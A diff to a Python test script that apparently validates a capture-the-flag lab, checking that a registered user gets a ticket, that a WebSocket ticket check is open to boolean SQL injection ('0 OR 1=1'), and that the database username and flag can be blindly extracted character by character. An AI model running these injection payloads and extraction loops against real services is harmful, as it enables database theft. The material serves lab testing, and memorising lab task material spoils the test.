@@ -210,22 +210,37 @@ _, leaked = get('/tiny/uploads/' + name)
 assert 'soc-player.soccer.htb' in leaked and '127.0.0.1:3000' in leaked, leaked
 assert 'FLAG_FILE=ABSENT' in leaked and 'DB_SEED=UNREADABLE' in leaked and 'NODE_SOURCE=UNREADABLE' in leaked
 
-print('[5/9] HTTP vhost and MariaDB-backed supporter registration')
+print('[5/10] Secondary vhost mirrors the club site and exposes Match')
 _, second = get('/', host='soc-player.soccer.htb')
-assert 'Ticket Office' in second
+assert 'Every match starts here.' in second and 'href="/matches"' in second
+assert 'href="/register"' in second and 'href="/login"' in second
+_, matches_page = get('/matches', host='soc-player.soccer.htb')
+assert 'Matches' in matches_page and '/api/matches' in matches_page
+_, matches_json = get('/api/matches', host='soc-player.soccer.htb')
+matches = json.loads(matches_json)
+assert len(matches) >= 2
+assert any(match['status'] == 'completed' for match in matches)
+assert any(match['status'] == 'upcoming' for match in matches)
+_, registration_page = get('/register', host='soc-player.soccer.htb')
+assert 'Create your account' in registration_page
 _, login_screen = get('/check', host='soc-player.soccer.htb')
-assert 'Supporter sign in' in login_screen and 'Check a ticket' not in login_screen
+assert 'Supporter sign in' in login_screen and 'Check your ticket' not in login_screen
+
+print('[6/10] MariaDB-backed registration issues a unique complimentary ticket')
 fan = 'fan_' + uuid.uuid4().hex[:8]
 fan_password = 'strong-local-password'
 _, registered = post_form('/register', {'username':fan,'password':fan_password}, host='soc-player.soccer.htb')
-assert 'Check a ticket' in registered and 'new WebSocket' in registered
+assert 'Check your ticket.' in registered and 'Your complimentary match ticket' in registered
 _, profile = get('/api/me', host='soc-player.soccer.htb')
-assert json.loads(profile)['username'] == fan
+profile_data = json.loads(profile)
+assert profile_data['username'] == fan
+ticket_id = int(profile_data['ticket_id'])
+assert 100000 <= ticket_id <= 999999
 cookies = '; '.join(c.name + '=' + c.value for c in jar if c.name == 'soccer.sid')
 assert 'soccer.sid=' in cookies, 'No signed supporter session cookie'
-print('PASS: supporter account stored in MariaDB and HTTP session created')
+print('PASS: supporter account, password hash, assigned ticket and HTTP session persisted')
 
-print('[6/9] Session-gated real WebSocket / MariaDB boolean oracle')
+print('[7/10] Session-gated real WebSocket / MariaDB boolean oracle')
 try:
     probe = WebSocketClient(SOCKET, timeout=15)
     probe.close()
@@ -233,19 +248,19 @@ try:
 except ConnectionError as err:
     assert '401' in str(err), str(err)
 ws = WebSocketClient(SOCKET, timeout=15, cookie=cookies)
-assert check(ws, '86881')
+assert check(ws, str(ticket_id))
 assert not check(ws, '999999')
 assert check(ws, '0 OR 1=1')
 assert not check(ws, '0 OR 1=2')
 
-print('[7/9] Blindly extract database username')
+print('[8/10] Blindly extract database username')
 account = "(SELECT username FROM accounts WHERE id=1)"
 name_length = extract_number(ws, 'LENGTH(' + account + ')', 20)
 assert name_length == len('player')
 user = ''.join(chr(extract_number(ws, 'ASCII(SUBSTRING(' + account + ',' + str(i) + ',1))', 126)) for i in range(1, name_length + 1))
 assert user == 'player', user
 
-print('[8/9] Extract actual per-instance flag over WebSocket only')
+print('[9/10] Extract actual per-instance flag over WebSocket only')
 expr = "(SELECT goal FROM accounts WHERE username='player')"
 length = extract_number(ws, 'LENGTH(' + expr + ')', 100)
 assert length == len(FLAG), (length, len(FLAG))
@@ -253,7 +268,7 @@ found = ''.join(chr(extract_number(ws, 'ASCII(SUBSTRING(' + expr + ',' + str(i) 
 assert found == FLAG, (found, FLAG)
 ws.close()
 
-print('[9/9] Flag is not in public HTTP routes')
+print('[10/10] Flag is not in public HTTP routes; logout and re-login preserve ticket')
 try:
     get('/user.txt')
     raise AssertionError('Flag is publicly reachable')
@@ -262,8 +277,15 @@ except urllib.error.HTTPError as err:
 _, signed_out = post_form('/logout', {}, host='soc-player.soccer.htb')
 assert 'Supporter sign in' in signed_out
 _, after_logout = get('/check', host='soc-player.soccer.htb')
-assert 'Supporter sign in' in after_logout and 'Check a ticket' not in after_logout
+assert 'Supporter sign in' in after_logout and 'Check your ticket' not in after_logout
+try:
+    get('/api/me', host='soc-player.soccer.htb')
+    raise AssertionError('Unauthenticated API returned supporter details')
+except urllib.error.HTTPError as err:
+    assert err.code == 401
 _, logged_in = post_form('/login', {'username':fan,'password':fan_password}, host='soc-player.soccer.htb')
-assert 'Check a ticket' in logged_in, 'Persisted supporter login failed'
-print('PASS: real supporter logout and re-login with MariaDB account')
+assert 'Check your ticket.' in logged_in, 'Persisted supporter login failed'
+_, profile_after_login = get('/api/me', host='soc-player.soccer.htb')
+assert int(json.loads(profile_after_login)['ticket_id']) == ticket_id
+print('PASS: real supporter logout, login and assigned ticket persistence')
 print('PASS: upstream file manager -> PHP foothold -> vhost -> MariaDB WebSocket SQLi -> ' + found)
